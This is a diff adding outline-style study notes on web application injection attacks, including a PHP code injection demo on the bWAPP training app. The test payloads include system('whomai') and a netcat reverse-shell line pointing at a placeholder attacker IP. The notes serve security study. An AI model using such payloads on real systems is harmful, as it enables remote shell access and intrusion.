@@ -1,3 +1,19 @@
+App Vulnerabilities: Injection Attacks
+--------------------------------------
+
+-   Injections
+    -   Command
+    -   Code
+        -   Leverages coding language
+            -   DEMO: PHP Code Injection on BWAPP
+                -   Test with
+                    -   `phpinfo()`
+                    -   `system("whomai")`
+                    -   `nc -nv attackerIP port -e /bin/bash`
+
+App Vulnerabilities: SQL Injection Attacks
+------------------------------------------
+
 -   SQL
     -   Login/Auth Bypass
     -   Error-based
